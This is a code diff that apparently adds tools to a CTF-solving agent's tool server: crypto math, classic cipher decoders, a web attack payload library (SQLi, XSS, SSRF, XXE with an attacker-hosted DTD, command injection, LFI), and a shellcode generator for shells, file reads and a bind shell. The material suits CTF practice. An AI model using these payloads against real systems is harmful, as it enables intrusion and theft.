@@ -956,6 +956,347 @@ def _scan_decoys(text_or_path: str) -> str:
     return json.dumps({"flag_like": flags[:20], "decoy_lines": lines[:20]})[:3000]
 
 
+# ---------------------------------------------------------------- classic crypto, math, payloads
+
+
+def _factor_int(n: int) -> dict:
+    out: dict[int, int] = {}
+    d = 2
+    while d * d <= n:
+        while n % d == 0:
+            out[d] = out.get(d, 0) + 1
+            n //= d
+        d += 1 if d == 2 else 2
+    if n > 1:
+        out[n] = out.get(n, 0) + 1
+    return out
+
+
+def _crt(rems: list[int], mods: list[int]) -> tuple[int, int] | None:
+    x, M = 0, 1
+    for r, m in zip(rems, mods):
+        g = math.gcd(M, m)
+        if (r - x) % g:
+            return None
+        m1 = m // g
+        k = ((r - x) // g) * (pow(M // g, -1, m1) if m1 > 1 else 1) % m1 if m1 else 0
+        x = (x + M * k) % (M * m1)
+        M *= m1
+    return x % M, M
+
+
+def _bsgs(g: int, h: int, p: int) -> int | None:
+    order = p - 1
+    m = math.isqrt(order) + 1
+    table: dict[int, int] = {}
+    e = 1
+    for j in range(m):
+        table.setdefault(e, j)
+        e = e * g % p
+    factor = pow(pow(g, m, p), -1, p)
+    gamma = h % p
+    for i in range(m):
+        if gamma in table:
+            return i * m + table[gamma]
+        gamma = gamma * factor % p
+    return None
+
+
+def _crypto_math(op: str, a: list | None = None, b: list | None = None) -> str:
+    op = op.lower()
+    aa = [int(x, 0) for x in (a or [])]
+    bb = [int(x, 0) for x in (b or [])]
+    try:
+        if op in ("inv", "modinv", "mod_inverse"):
+            if len(aa) == 2:
+                A, M = aa
+            elif len(aa) == 1 and len(bb) == 1:
+                A, M = aa[0], bb[0]
+            else:
+                return "inv needs [A, M]"
+            if math.gcd(A, M) != 1:
+                return json.dumps({"error": "not invertible", "gcd": math.gcd(A, M)})
+            return json.dumps({"inv": pow(A, -1, M), "modulus": M})
+        if op == "crt":
+            if len(aa) != len(bb) or not aa:
+                return "crt needs equal-length residues a and moduli b"
+            r = _crt(aa, bb)
+            return json.dumps({"error": "inconsistent"}) if r is None else json.dumps({"x": r[0], "modulus": r[1]})
+        if op in ("gcd", "lcm"):
+            if len(aa) < 2:
+                return f"{op} needs 2+ values"
+            v = aa[0]
+            for x in aa[1:]:
+                v = math.gcd(v, x) if op == "gcd" else v * x // math.gcd(v, x)
+            return json.dumps({op: v})
+        if op in ("phi", "euler_phi", "factor"):
+            if not aa:
+                return "phi/factor needs a value"
+            n = abs(aa[0])
+            fac = _factor_int(n)
+            if op == "factor":
+                return json.dumps({str(k): v for k, v in fac.items()})
+            phi = n
+            for p_ in fac:
+                phi = phi // p_ * (p_ - 1)
+            return json.dumps({"phi": phi, "factors": {str(k): v for k, v in fac.items()}})
+        if op in ("dlog", "discrete_log"):
+            if len(aa) != 3:
+                return "discrete_log needs [g, h, p] (solve g^x = h mod p)"
+            x = _bsgs(aa[0], aa[1], aa[2])
+            return json.dumps({"x": x} if x is not None else {"error": "no solution found (p-1 bound)"})
+        if op in ("primitive_root", "generator"):
+            if not aa:
+                return "primitive_root needs a prime p"
+            p_ = aa[0]
+            fac = _factor_int(p_ - 1)
+            for g in range(2, p_):
+                if all(pow(g, (p_ - 1) // q, p_) != 1 for q in fac):
+                    return json.dumps({"primitive_root": g, "p": p_})
+            return json.dumps({"error": "none found"})
+        return "unknown op: inv|crt|gcd|lcm|phi|factor|discrete_log|primitive_root"
+    except Exception as exc:  # noqa: BLE001
+        return f"error: {type(exc).__name__}: {exc}"
+
+
+_PF_SQUARE = "abcdefghijklmnopqrstuvwxyz"
+
+
+def _playfair_square(key: str) -> list[str]:
+    key = re.sub(r"[^a-z]", "", key.lower().replace("j", "i")) or _PF_SQUARE
+    seen = []
+    for ch in key + _PF_SQUARE:
+        if ch == "j":
+            continue
+        if ch not in seen:
+            seen.append(ch)
+    return seen
+
+
+def _playfair(text: str, key: str, mode: str) -> str:
+    sq = _playfair_square(key)
+    pos = {ch: (i // 5, i % 5) for i, ch in enumerate(sq)}
+    text = re.sub(r"[^a-z]", "", text.lower().replace("j", "i"))
+    if mode == "encode":
+        pairs = []
+        i = 0
+        while i < len(text):
+            a = text[i]
+            b_ = text[i + 1] if i + 1 < len(text) else "x"
+            if a == b_:
+                pairs.append((a, "x"))
+                i += 1
+            else:
+                pairs.append((a, b_))
+                i += 2
+    else:
+        pairs = [(text[i], text[i + 1]) for i in range(0, len(text) - 1, 2)]
+    out = []
+    for a, b_ in pairs:
+        ra, ca = pos.get(a, (0, 0))
+        rb, cb = pos.get(b_, (0, 0))
+        if ra == rb:
+            ca, cb = (ca + 1) % 5, (cb + 1) % 5
+        elif ca == cb:
+            ra, rb = (ra + 1) % 5, (rb + 1) % 5
+        else:
+            ca, cb = cb, ca
+        out.append(sq[ra * 5 + ca])
+        out.append(sq[rb * 5 + cb])
+    return "".join(out)
+
+
+def _rail_fence(text: str, rails: int, decode: bool) -> str:
+    if rails < 2:
+        return text
+    pattern = []
+    r, step = 0, 1
+    for _ in range(len(text)):
+        pattern.append(r)
+        if r == 0:
+            step = 1
+        elif r == rails - 1:
+            step = -1
+        r += step
+    if decode:
+        order = sorted(range(len(text)), key=lambda i: pattern[i])
+        out = [""] * len(text)
+        for ch, idx in zip(text, order):
+            out[idx] = ch
+        return "".join(out)
+    rows = [""] * rails
+    for ch, r_ in zip(text, pattern):
+        rows[r_] += ch
+    return "".join(rows)
+
+
+def _classic_cipher(cipher: str, text: str, key: str = "", mode: str = "decode") -> str:
+    c = cipher.lower()
+    decode = mode.lower() != "encode"
+    if c == "atbash":
+        out_ab = []
+        for ch in text:
+            if "A" <= ch <= "Z":
+                out_ab.append(chr(ord("Z") - (ord(ch) - ord("A"))))
+            elif "a" <= ch <= "z":
+                out_ab.append(chr(ord("z") - (ord(ch) - ord("a"))))
+            else:
+                out_ab.append(ch)
+        return "".join(out_ab)
+    if c == "rot":
+        n = int(key) if key else 13
+        shift = -n if decode else n
+        return "".join(chr((ord(ch) - 65 + shift) % 26 + 65) if "A" <= ch <= "Z" else
+                       chr((ord(ch) - 97 + shift) % 26 + 97) if "a" <= ch <= "z" else ch for ch in text)
+    if c == "affine":
+        parts = [int(x) for x in re.split(r"[,\s]+", key.strip())] if key.strip() else [5, 8]
+        a_, b_ = parts[0], parts[1]
+        if decode:
+            ainv = pow(a_, -1, 26)
+            return "".join(chr((ainv * (ord(ch) - 65 - b_)) % 26 + 65) if "A" <= ch <= "Z" else
+                           chr((ainv * (ord(ch) - 97 - b_)) % 26 + 97) if "a" <= ch <= "z" else ch for ch in text)
+        return "".join(chr((a_ * (ord(ch) - 65) + b_) % 26 + 65) if "A" <= ch <= "Z" else
+                       chr((a_ * (ord(ch) - 97) + b_) % 26 + 97) if "a" <= ch <= "z" else ch for ch in text)
+    if c == "railfence":
+        if key.strip():
+            return _rail_fence(text, int(key), decode)
+        scored = [(_quick_english(_rail_fence(text, r, True)), r, _rail_fence(text, r, True)) for r in range(2, 9)]
+        scored.sort(reverse=True)
+        return f"rails={scored[0][1]}: {scored[0][2]}"
+    if c == "vigenere":
+        k = re.sub(r"[^a-z]", "", key.lower()) or "a"
+        out = []
+        ki = 0
+        for ch in text:
+            if ch.isalpha():
+                sh = ord(k[ki % len(k)]) - 97
+                if decode:
+                    sh = -sh
+                base = 65 if ch.isupper() else 97
+                out.append(chr((ord(ch) - base + sh) % 26 + base))
+                ki += 1
+            else:
+                out.append(ch)
+        return "".join(out)
+    if c == "playfair":
+        return _playfair(text, key, "decode" if decode else "encode")
+    if c in ("polybius", "tap"):
+        alpha = re.sub(r"[^a-z]", "", key.lower().replace("j", "i")) or "abcdefghiklmnopqrstuvwxyz"
+        sq = sorted(set(alpha), key=alpha.index) + [x for x in "abcdefghiklmnopqrstuvwxyz" if x not in alpha]
+        sq = sq[:25]
+        if decode:
+            digits = [int(d) for d in re.findall(r"[1-5]", text)]
+            out = []
+            for i in range(0, len(digits) - 1, 2):
+                out.append(sq[(digits[i] - 1) * 5 + digits[i + 1] - 1])
+            return "".join(out)
+        pos = {ch: (i // 5 + 1, i % 5 + 1) for i, ch in enumerate(sq)}
+        return " ".join("".join(map(str, pos.get(ch, (0, 0)))) for ch in text.lower() if ch in pos)
+    if c == "bacon":
+        letters = "abcdefghiklmnopqrstuvwxyz"  # 24-letter variant (i/j, u/v)
+        bits = re.sub(r"[^ab01]", "", text.lower())
+        bits = "".join("a" if b == "0" else b for b in bits)
+        if len(bits) % 5:
+            bits = bits[: len(bits) // 5 * 5]
+        groups = [bits[i:i + 5] for i in range(0, len(bits), 5)]
+        return "".join(letters[int(g.replace("a", "0").replace("b", "1"), 2)] if int(g.replace("a", "0").replace("b", "1"), 2) < len(letters) else "?" for g in groups)
+    return "unsupported cipher: atbash|rot|affine|railfence|vigenere|playfair|polybius|tap|bacon"
+
+
+_ENG_FREQ = {"e": 12.7, "t": 9.06, "a": 8.17, "o": 7.51, "i": 6.97, "n": 6.75,
+             "s": 6.33, "h": 6.09, "r": 5.99, "d": 4.25, "l": 4.03, "c": 2.78,
+             "u": 2.76, "m": 2.41, "w": 2.36, "f": 2.23, "g": 2.02, "y": 1.97,
+             "p": 1.93, "b": 1.29, "v": 0.98, "k": 0.77, "j": 0.15, "x": 0.15,
+             "q": 0.10, "z": 0.07}
+
+
+_COMMON_BIGRAMS = set("th he in er an re on at en nd ti es or te of ed is it al ar st to nt ng "
+                      "se ha as ou io le ve co me de hi ri ro ic ne ea ra ce li ch ll be ma si om ur "
+                      "ca ge il ta el la by no us tr".split())
+
+
+def _quick_english(s: str) -> float:
+    score = 0.0
+    low = s.lower()
+    for ch in low:
+        if ch == " ":
+            score += 1.5
+        elif ch.isalpha():
+            score += 0.15 * math.log(_ENG_FREQ.get(ch, 0.05) / 100.0)
+    score += sum(1.0 for i in range(len(low) - 1) if low[i:i + 2] in _COMMON_BIGRAMS)
+    return score
+
+
+_PAYLOADS = {
+    "sqli": ["' OR '1'='1' -- -", "' OR 1=1#", "admin'-- -", "' UNION SELECT NULL,NULL-- -",
+             "' AND SLEEP(5)-- -", "' AND 1=2-- -", "\" OR \"\"=\"", "') OR ('1'='1"],
+    "xss": ["<script>alert(1)</script>", "\"><img src=x onerror=alert(1)>", "<svg/onload=alert(1)>",
+            "'-alert(1)-'", "javascript:alert(1)", "<iframe srcdoc=<script>alert(1)</script>>"],
+    "ssti": ["{{7*7}}", "{{7*'7'}}", "${7*7}", "<%= 7*7 %>", "#{7*7}", "{{config}}", "{{self.__init__.__globals__}}"],
+    "ssrf": ["http://127.0.0.1:80/", "http://localhost:8080/", "http://169.254.169.254/latest/meta-data/",
+             "file:///etc/passwd", "http://[::1]/", "http://0.0.0.0/"],
+    "xxe": ["<!DOCTYPE foo [<!ENTITY xxe SYSTEM \"file:///etc/passwd\">]><foo>&xxe;</foo>",
+            "<!DOCTYPE foo [<!ENTITY % xxe SYSTEM \"http://attacker/evil.dtd\"> %xxe;]>"],
+    "cmdi": ["; id", "| id", "|| id", "& id", "`id`", "$(id)", "%0aid", ";cat${IFS}/etc/passwd"],
+    "lfi": ["../../../../etc/passwd", "....//....//etc/passwd", "..%2f..%2f..%2fetc%2fpasswd",
+            "php://filter/convert.base64-encode/resource=index.php", "php://input", "data://text/plain,<?php system('id');?>",
+            "/proc/self/environ", "....\\\\....\\\\windows\\\\win.ini"],
+    "jwt": ["alg=none: eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.<payload>.", "alg confusion: RS256->HS256 with public key",
+            "weak secret: hashcat -m 16500 token wordlist", "kid path traversal: {\"kid\":\"../../../../dev/null\"}"],
+    "deser": ["PHP: O:8:\"stdClass\":0:{}", "Python: gASV... pickle payload", "Java: rO0AB...",
+              "Node: {\"__proto__\":{\"isAdmin\":true}}", "YAML: !!python/object/apply:os.system [\"id\"]"],
+    "smuggling": ["CL.TE: Content-Length: 13 / Transfer-Encoding: chunked",
+                  "TE.CL: Transfer-Encoding: chunked / Content-Length: 3", "TE.TE: obfuscate Transfer-Encoding header"],
+    "graphql": ["{__schema{types{name fields{name}}}}", "{__typename}"],
+    "csrf": ["<form action=\"http://target/\" method=POST><input name=x value=y></form><script>document.forms[0].submit()</script>"],
+    "cors": ["Origin: null", "Origin: https://evil.com", "Origin: https://target.com.evil.com"],
+    "prototype": ["__proto__[isAdmin]=true", "constructor[prototype][isAdmin]=true", "__proto__.polluted=1"],
+    "upload": [".phtml", ".php5", ".php.jpg", ".htaccess", "file.php%00.jpg", "file.php/."],
+    "waf": ["/**/UNION/**/SELECT", "UNION%0aSELECT", "uNiOn SeLeCt", "%55NION SELECT", "UNION%20SELECT",
+            "/*!50000UNION*/ SELECT", "UNION DISTINCT SELECT"],
+}
+
+
+def _web_payloads(kind: str, context: str = "") -> str:
+    k = kind.lower().strip()
+    hits = {}
+    if k in _PAYLOADS:
+        hits[k] = _PAYLOADS[k]
+    else:
+        for key, vals in _PAYLOADS.items():
+            if k in key or key in k:
+                hits[key] = vals
+    if not hits:
+        return "unknown kind; try: " + ", ".join(sorted(_PAYLOADS))
+    out = []
+    for key, vals in hits.items():
+        out.append(f"[{key}]")
+        out.extend(f"  {v}" for v in vals)
+    return "\n".join(out)[:3000]
+
+
+def _shellcode_gen(arch: str = "amd64", kind: str = "sh", path: str = "/etc/passwd") -> str:
+    py = Path.home() / ".ctf-tools" / "venv" / "bin" / "python"
+    if not py.exists():
+        return "tools venv python not found"
+    code = r"""
+import sys, json
+from pwn import asm, shellcraft, context
+arch, kind, path = sys.argv[1], sys.argv[2], sys.argv[3]
+context.clear(arch=arch)
+if kind in ("sh", "shell", "execve"):
+    sc = asm(shellcraft.sh())
+elif kind in ("cat", "readfile", "orw"):
+    sc = asm(shellcraft.cat(path))
+elif kind in ("bind", "bindshell"):
+    sc = asm(shellcraft.bindsh(4444))
+else:
+    print(json.dumps({"error": "unknown kind: sh|cat|bind"})); sys.exit(0)
+print(json.dumps({"arch": arch, "kind": kind, "length": len(sc), "hex": sc.hex()}))
+"""
+    return _run([str(py), "-c", code, arch, kind, path], timeout=60)[:2000]
+
+
 # ---------------------------------------------------------------- registry
 
 
@@ -1154,6 +1495,21 @@ TOOLS = [
      ["candidate"], lambda a: _verify_flag(a["candidate"], a.get("evidence_paths"))),
     ("scan_decoys", "Surface decoy instructions and flag-like strings in text or a file.",
      _s(text_or_path={"type": "string"}), ["text_or_path"], lambda a: _scan_decoys(a["text_or_path"])),
+    # classic crypto / math / payload library / shellcode
+    ("crypto_math", "Math helpers: inv, crt, gcd, lcm, phi, factor, discrete_log, primitive_root.",
+     _s(op={"type": "string"}, a={"type": "array", "items": {"type": "string"}},
+        b={"type": "array", "items": {"type": "string"}}), ["op"],
+     lambda a: _crypto_math(a["op"], a.get("a"), a.get("b"))),
+    ("classic_cipher", "Decode/encode atbash, rot, affine, railfence, vigenere, playfair, polybius/tap, bacon.",
+     _s(cipher={"type": "string"}, text={"type": "string"}, key={"type": "string"}, mode={"type": "string"}),
+     ["cipher", "text"],
+     lambda a: _classic_cipher(a["cipher"], a["text"], a.get("key", ""), a.get("mode", "decode"))),
+    ("web_payloads", "Curated payload library: sqli, xss, ssti, ssrf, xxe, cmdi, lfi, jwt, deser, smuggling, ...",
+     _s(kind={"type": "string"}, context={"type": "string"}), ["kind"],
+     lambda a: _web_payloads(a["kind"], a.get("context", ""))),
+    ("shellcode_gen", "Generate pwntools shellcode for amd64/i386 (sh, cat <path>, bind).",
+     _s(arch={"type": "string"}, kind={"type": "string"}, path={"type": "string"}), [],
+     lambda a: _shellcode_gen(a.get("arch", "amd64"), a.get("kind", "sh"), a.get("path", "/etc/passwd"))),
 ]
 
 PROMPTS = [
